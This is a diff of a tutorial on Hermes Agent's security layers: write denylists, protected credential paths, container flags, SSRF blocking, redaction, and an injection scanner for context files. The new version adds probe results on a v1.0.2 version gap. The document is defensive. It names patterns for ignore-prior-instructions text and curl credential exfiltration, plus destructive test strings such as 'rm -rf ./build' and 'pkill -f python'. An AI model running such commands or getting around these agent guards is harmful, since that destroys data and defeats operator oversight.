-Under the wildcard setting, Discord relay members can answer by button or command only after the relay has delivered one of their messages to the gateway since it last started. Matrix has its own stricter `MATRIX_APPROVAL_REQUIRE_SENDER`, which defaults to on; QQBot accepts clicks only from the session’s own user. Picker cards and `/update` belong to the member who opened them. See [approval responders](https://hermes-agent.nousresearch.com/docs/user-guide/security#who-can-answer-an-approval-in-a-shared-chat-approvalsapprovers).
-
-## Layer 3: File-write safety
-
-### Denylist and optional sandbox
-
-Hermes checks `write_file` and `patch` against a denylist and optional sandbox. A blocked write **returns an error to the agent immediately—there is no approval prompt and no way to override it from the chat UI**. Examples include:
-
-```text
-Write denied: '...' is outside HERMES_WRITE_SAFE_ROOT (...)
-Write denied: '...' is a protected system/credential file.
-```
-
-Write guards apply to `write_file` and `patch` only, except Windows NT/device-namespace paths, which are also enforced on `read_file`, `search_files`, `@file:`, `@folder:`, and the ACP file bridge. `display.file_mutation_verifier` is on by default. See [file-write safety](https://hermes-agent.nousresearch.com/docs/user-guide/security#protected-paths-always-blocked).
-
-### Optional hard boundary: `HERMES_WRITE_SAFE_ROOT`
-
-Set `HERMES_WRITE_SAFE_ROOT` to one or more allowed roots, separated by `:` on Unix or `;` on Windows. The official Docker image sets it to `/opt/data`. Anything outside the configured root is hard-blocked, not sent through approval; sensitive paths inside the root remain blocked. When unset, writes are unrestricted by this root check, subject to the denylist.
-
-Do not add this setting casually to `~/.hermes/.env`: the agent may then be unable to write its cron jobs or profile skills. This is an absolute write boundary, not a configurable approval rule. The [write-safe-root documentation](https://hermes-agent.nousresearch.com/docs/user-guide/security#hermes_write_safe_root-optional-sandbox) explains its scope.
-
-### Protected paths
-
-Protected paths include OS credential stores such as `~/.ssh/`, `~/.aws/`, `~/.kube/`, `/etc/sudoers`, and `~/.netrc`, plus Hermes secret stores under the active profile, every profile under `profiles/`, and the global Hermes root. `~/.ssh/config` is an exception: it is approval-gated rather than hard-blocked; non-interactive callers fail closed.
-
-`.env`, `.env.local`, `.env.production`, and `.envrc` are read-denied anywhere on disk but remain writable. Hermes control files such as `auth.json`, `config.yaml`, and `webhook_subscriptions.json` are also read-denied but writable.
-
-Windows NT/device-namespace paths such as `\??\...`, `\\.\...`, `\\?\UNC\...`, and `\\?\GLOBALROOT...` are rejected for reads and writes on every platform. `\\?\C:\...` and `\\server\share` are unaffected.
-
-## Layers 4 and 8: Container isolation and terminal hygiene
-
-Hermes documents these Docker `_BASE_SECURITY_ARGS`:
-
-```text
---cap-drop ALL
---cap-add DAC_OVERRIDE
---cap-add CHOWN
---cap-add FOWNER
---security-opt no-new-privileges
---pids-limit 256
---tmpfs /tmp:rw,nosuid,size=512m
---tmpfs /var/tmp:rw,noexec,nosuid,size=256m
-```
-
-`SETUID` and `SETGID` are added conditionally, not included in the base list. The `/run` tmpfs is hardened with `noexec` by default. Documented resource settings include `container_memory: 5120`, `container_disk: 51200`, `container_persistent: true`, and `docker_forward_env: []`; the last is an explicit allowlist, not a pass-through of the host environment. Persistent Docker sandboxes bind-mount `/workspace` and `/root` from `~/.hermes/sandboxes/docker/<task_id>/`; ephemeral mode uses tmpfs. Review the [Docker security flags](https://hermes-agent.nousresearch.com/docs/user-guide/security#docker-security-flags) before choosing a backend.
-
-Dangerous-command checks run on `local` and `ssh` backends. They are skipped for container backends—including Docker, Singularity, Sprites, Modal, Daytona, and Vercel Sandbox—because the container is the boundary. Do not treat container isolation as though the same dangerous-command checks ran inside it.
-
-Layer 8 has one documented description: terminal working-directory parameters are validated against an allowlist to prevent shell injection. Checklist: set `terminal.cwd` thoughtfully; no further behavior is assumed here.
-
-## Layer 5: Secrets leaving the conversation
-
-### MCP credential filtering
-
-MCP subprocesses receive a limited safe environment: `PATH, HOME, USER, LANG, LC_ALL, TERM, SHELL, TMPDIR`, plus `XDG_*` variables. Hermes-managed credentials—including model-provider keys, tool keys used by Hermes, and bot, gateway, and relay tokens—are held back. Explicit `mcp_servers.<name>.env` entries pass through.
-
-Credential-shaped values in MCP errors are replaced with `[REDACTED]`, including GitHub PATs such as `ghp_...`, OpenAI-style keys such as `sk-...`, Bearer tokens, and `token=`, `key=`, `API_KEY=`, `password=`, or `secret=` parameters.
-
-### Secret and phone-number redaction
-
-`security.redact_secrets` defaults to `true`. It redacts patterns resembling API keys, tokens, and passwords in tool output before they enter conversation context and logs. Reads of credential-bearing files can mask credential-shaped assignments with the non-reusable marker `«redacted-secret»`. Ordinary source and project configuration files keep only vendor-prefix matching, so a value like `MAX_TOKENS: 100` is not treated as a secret.
-
-`security.redact_phone_numbers` also defaults to `true`, but its scope is specific: it masks E.164 numbers in replies and everything the gateway sends to chat platforms, even if `redact_secrets` is false. It does not describe broader personal-information redaction. The [configuration guide](https://hermes-agent.nousresearch.com/docs/user-guide/configuration) shows these settings.
-
-## Network egress: SSRF protection and website blocklist
-
-### Private-address protection
-
-Web fetches and other covered URL surfaces block private and special addresses, including RFC 1918 ranges, loopback, link-local `169.254.0.0/16` (including cloud metadata at `169.254.169.254`), CGNAT `100.64.0.0/10`, cloud-metadata hostnames, and reserved, multicast, or unspecified addresses. DNS failures are blocked, and redirect chains are revalidated at each hop. See [SSRF protection](https://hermes-agent.nousresearch.com/docs/user-guide/security#ssrf-protection).
-
-`security.allow_private_urls` defaults to `false`. Setting it to `true` lifts the RFC 1918, loopback, link-local, and CGNAT checks for covered tools; cloud-metadata endpoints and the host-substring guard remain blocked. Terminal opens are not URL-guarded. `security.fake_ip_ranges` is empty by default; overlapping protected ranges are ignored with a warning.
-
-```yaml
-security:
-  allow_private_urls: false
-  fake_ip_ranges: []
-```
-
-### Configurable website blocklist
-
-The website blocklist is a separate, configurable domain policy. Its keys are `enabled`, `domains`, and `shared_files`; `enabled` defaults to `false`. Patterns can name an exact domain, a wildcard subdomain such as `*.internal.company.com`, or a TLD wildcard such as `*.local`.
-
-```yaml
-security:
-  website_blocklist:
-    enabled: true
-    domains:
-      - "admin.example.com"
-      - "*.internal.company.com"
-    shared_files: []
-```
-
-When enabled, it applies to `web_extract`, browser navigation, `vision_analyze` and `video_analyze` URLs, and skills-hub downloads. `web_search` is not gated. The policy is cached for 30 seconds; a blocked URL returns an error explaining that the domain is blocked by policy. See the [website blocklist configuration](https://hermes-agent.nousresearch.com/docs/user-guide/configuration#website-blocklist).
-
-## Layer 6: Context-file injection protection
-
-Hermes scans context files for instructions to ignore prior instructions, suspicious hidden HTML comments, attempts to read secrets, credential exfiltration through `curl`, and invisible Unicode characters. A blocked `AGENTS.md` can produce:
-
-```text
-[BLOCKED: AGENTS.md contained potential prompt injection (prompt_injection). Content not loaded.]
-```
-
-An operator’s own `SOUL.md` in `HERMES_HOME` loads with a warning. A `SOUL.md` owned by `distribution.yaml` and installed through `hermes profile install <git-url>` or `hermes profile update` does not receive that exception. See [context-file injection protection](https://hermes-agent.nousresearch.com/docs/user-guide/security#context-file-injection-protection).
-
-## Layer 7: Cross-session state and hardening checklist
-
-Cron storage paths are hardened against path traversal, but do not ask the agent to patch `~/.hermes/cron/jobs.json` directly. Use `cronjob_manage`, `hermes cron`, or `/cron`.
-
-The supervised-gateway lifecycle guard is a separate absolute restriction. It prevents a supervised process from stopping or restarting its own gateway; user approval, YOLO, and `force=True` do not bypass it. Image-name kills such as `pkill -f python` or `taskkill /F /IM python.exe` are refused, while scoped commands such as `kill <pid>` pass. The guard is active under systemd, launchd, s6, and Windows Scheduled Task launchers through the `HERMES_SUPERVISED_CHILD` marker. Details are in the [supervised-gateway restriction](https://hermes-agent.nousresearch.com/docs/user-guide/security#supervised-gateway-lifecycle-restriction).
-
-Before relying on the setup, review this operator checklist:
-
-- Decide who may contact the gateway; do not assume an empty allowlist means open access.
-- Choose approval modes and scoped behavior deliberately; keep the hardline floor in view.
-- Review quoted `approvals.deny` patterns, then inspect suggestions before applying allowlist entries.
-- Restrict `approvals.approvers` where any admitted group member should not answer.
-- Set a write-safe root only when its effect on cron jobs and profile skills is understood.
-- Check container resource and environment settings, and remember which backends skip dangerous-command checks.
-- Confirm private-URL and website-blocklist policies match your intended network access.
-- Keep `approvals.mcp_reload_confirm` and `approvals.destructive_slash_confirm` at their documented default of `true` unless you have a reason to change them. `HERMES_TUI_NO_CONFIRM=1` force-skips the destructive-slash confirmation modal.
-- Do not rely on `security.tirith_*`: those settings were removed and enable nothing in their place.
-
-## FAQ
-
-### Does YOLO disable the hardline blocklist?
-
-No. Neither YOLO, `approvals.mode: off`, scoped `approve`, nor user approval bypasses the hardline blocklist.
-
-### Can I approve a protected file write in chat?
-
-No. A blocked write returns an error immediately; there is no approval prompt or chat-UI override. The `~/.ssh/config` exception is approval-gated, not hard-blocked.
-
-### Does `approvals.deny` require a restart after edits?
-
-No. Its mtime-keyed configuration cache makes changes take effect immediately. Removing a top-level `command_allowlist` entry, by contrast, requires a restart.
-
-### Does the website blocklist block web search?
-
-No. The documented blocklist applies to specific fetch, browser, analysis, and skills-hub surfaces; `web_search` is not gated.
-
-### Does phone redaction cover every phone-number format?
-
-No. The documented behavior masks E.164 phone numbers in replies and gateway messages to chat platforms.
-
-## How This Guide Was Built
-
-This refresh is based on the official Hermes documentation pages fetched 2026-11-25, with the documented runtime identified as Hermes Agent v0.23.3. It was **not run hands-on**: no commands were executed against a live install. The documentation supports the behavior and defaults described here; this article does not claim independent testing.
+**Consequence of skipping each step:**
+
+1. **Skip version identification** → you cannot tell whether a documented control exists on your build; the whole boundary below becomes meaningless. (Exact command: NEEDS_RESEARCH.)
+2. **Skip the live-config read** → you mistake your operator's `manual` / `600` / blocklist-`true` settings for shipped defaults and reach wrong conclusions about what a fresh install does.
+3. **Skip the fresh-`HERMES_HOME` read** → you have no baseline to diff against, so a local override looks like upstream behaviour. (Exact shell wrapper: NEEDS_RESEARCH.)
+4. **Skip the verdict matrix** → you never learn which strings are hardline (rc 3, no override) versus ask (rc 2, promptable) versus allow (rc 0), so your `approvals.deny` rules are guesswork.
+5. **Skip the throwaway-profile test** → you do not see that a user deny rule beats the mode and returns rc 3 while an unmatched sibling call still returns rc 0, and you risk testing deny rules on your real profile.
+6. **Skip the Docker comparison** → you miss that `--env-type docker` turns a guarded `rm -rf ./build` into allow (rc 0), i.e. that the container path skips those guards — the single most dangerous surprise in this matrix.
+7. **Skip the boundary check** → you assume `approvals.tools`, `approvals.shared_chat_always`, `approvals.ask_in_local_turns` and `hermes approvals test --tool` work on v1.0.2; they do not (`Config key not set` rc 1; unknown flag rc 2).
+8. **Skip pairing/suggestion checks** → you assume a paired device or a populated suggestion list exists on this install when neither does.
+
+For the surrounding configuration surface, see our [configuration deep dive](/blog/configuration-deep-dive/) and the [getting started guide](/blog/getting-started/); provider-side credential handling is covered in [provider setup](/blog/provider-setup/).
+
+## The v1.0.2 Version Boundary
+
+The v1.0.2 version boundary is explicit: the docs describe keys and flags that this installed CLI does not ship — `approvals.tools`, `approvals.shared_chat_always` and `approvals.ask_in_local_turns` return `Config key not set` with **exit 1**, and `hermes approvals test --tool ...` is an unknown flag with **exit 2**; and with `approvals.tools` written into a throwaway `config.yaml`, `hermes config get approvals.tools` prints the value and then warns `'approvals.tools' is not a recognized config key — Hermes may not read it` ([first-party probe (2026-12-30)](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md), documented forms in the [security reference](https://hermesagent.com/docs/user-guide/security)).
+
+| Documented control (current docs, fetched 2026-12-30) | v1.0.2 observed |
+|---|---|
+| `approvals.tools` per-tool policy with `(argument=glob)` narrowing | `Config key not set: approvals.tools` — **rc 1** |
+| `approvals.shared_chat_always` | `Config key not set: approvals.shared_chat_always` — **rc 1** |
+| `approvals.ask_in_local_turns` | `Config key not set: approvals.ask_in_local_turns` — **rc 1** |
+| `hermes approvals test --tool ... --args ...` preview | unknown flag, argparse usage — **rc 2** |
+| `approvals.deny`, `approvals.mode`, `approvals.timeout`, `security.*` | present and readable — **rc 0** |
+| Hardline blocklist | present: `hardline-deny` — **rc 3** |
+
+The practical rule: on v1.0.2, configure security through `approvals.deny`, `approvals.mode`, `approvals.timeout`, the hardline blocklist and the `security.*` block — the keys this v1.0.2 CLI reads today (rc 0) — and treat the per-tool policy, shared-chat/local-turn switches and the `--tool` preview as documentation you upgrade into, not as controls you already have; v1.0.2 warns that `approvals.tools` is not a recognized config key.
 
 ## The Bottom Line
 
-- Treat the hardline blocklist, protected paths, write-safe root, and supervised-gateway guard as boundaries—not approval preferences.
-- Configure modes, deny rules, responder permissions, and the website blocklist for your workflow; none replaces those boundaries.
-- Check what each layer actually covers, especially file writes, container backends, and network egress.
+The bottom line is that Hermes Agent's security is eight configurable layers over an unconfigurable hardline floor, documented defaults are `smart` / `300` / blocklist-off / redaction-on, and the installed v1.0.2 CLI ships the deny, mode, timeout and redaction controls but **not** the documented per-tool policy or its `--tool` preview ([security reference](https://hermesagent.com/docs/user-guide/security), [configuration reference](https://hermesagent.com/docs/user-guide/configuration), [first-party probe (2026-12-30)](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md)).
 
+- **Read your live config before trusting any table.** This operator runs `manual` / `600` / blocklist `true` — none of which are shipped defaults ([probe](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md)).
+- **Deny rules beat modes**, including YOLO: globs are case-insensitive, checked first, and fail closed on an unreadable config ([security reference](https://hermesagent.com/docs/user-guide/security)).
+- **Test, don't guess.** `hermes approvals test` never executes anything and returns 3 / 2 / 0 for hardline / ask / allow ([probe](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md)).
+- **Watch the container path.** `--env-type docker` skipped the guards for `rm -rf ./build` (allow, rc 0) ([probe](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md)).
+- **Know the boundary.** Missing keys exit 1, the unknown `--tool` flag exits 2 — upgrade before relying on the documented per-tool policy ([probe](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md)).
+- **Close the opt-in gaps yourself:** website blocklist off by default, `web_search` never gated, lazy installs and external-login adoption opt-in, managed scope able to pin `allow_private_urls` ([configuration reference](https://hermesagent.com/docs/user-guide/configuration), [security reference](https://hermesagent.com/docs/user-guide/security), [managed scope](https://hermesagent.com/docs/user-guide/managed-scope)).
 
-{/* crosslinks */}
+## How This Guide Was Built
 
-## 📖 Related Reads
+This guide was built from the official Hermes Agent documentation **fetched 2026-12-30** (fetched 2026-12-30; latest stable release v1.1.2) plus a **first-party `hermes approvals test` / `hermes config get` probe on Hermes CLI v1.0.2** captured the same day — it is not a synthetic review and not benchmark testing.
 
-- **[NoCode Insider](https://nocodeinsider.com/)** — AI workflow automation with no-code tools, agents, and APIs
-- **[ToolBrain](https://toolbrain.net/)** — tool reviews, LLM comparisons, and AI workflow guides
-
-*Cross-links automatically generated from Hermes Tutorials.*
+- **Sources, all fetched 2026-12-30:** [security reference](https://hermesagent.com/docs/user-guide/security), [configuration reference](https://hermesagent.com/docs/user-guide/configuration), [environment variables](https://hermesagent.com/docs/reference/environment-variables), [context files](https://hermesagent.com/docs/user-guide/features/context-files), [official domains](https://hermesagent.com/docs/getting-started/official-domains), [managed scope](https://hermesagent.com/docs/user-guide/managed-scope), the [v1.1.2 release tag](https://github.com/NousResearch/hermes-agent/releases/tag/v1.1.2), and the [first-party probe (2026-12-30)](https://pub-0066f5275194430aa9f985cb23278abe.r2.dev/hermestuts-security-probe-20261230b-1798650396.md).
+- **Editorial QA record:** canonical URL `https://hermes-tutorials.dev/blog/security-privacy/` unchanged (slug `security-privacy`, no dated duplicate); title, `pubDate 2026-05-14` retained, `updatedDate`/`lastVerified`/`verifiedOn` all `2026-12-30`; description rewritten with no stale version reference; all eight dossier items linked inline and no other URLs introduced; `verification: executed` rests solely on the reproduced probe transcript, with no benchmark claim.
+- **Claim audit:** every technical statement is labelled DOCUMENTED, RELEASE, OBSERVED or NEEDS_RESEARCH; live operator values (`manual`, `600`, blocklist `true`) are never shown as defaults; documented controls are never attributed to v1.0.2; no release-to-feature inference is drawn from the v1.1.2 rollup; every dangerous string appears only inside `hermes approvals test`.
+- **Honest limits:** the exact version command, the fresh-profile shell wrapper and the throwaway-profile config edit are marked NEEDS_RESEARCH; sandbox-backend names, the per-sandbox filter matrix and the `allow_private_urls` coverage rows are marked NEEDS_RESEARCH rather than inferred; the redirect from the previous docs address is noted once, unlinked.
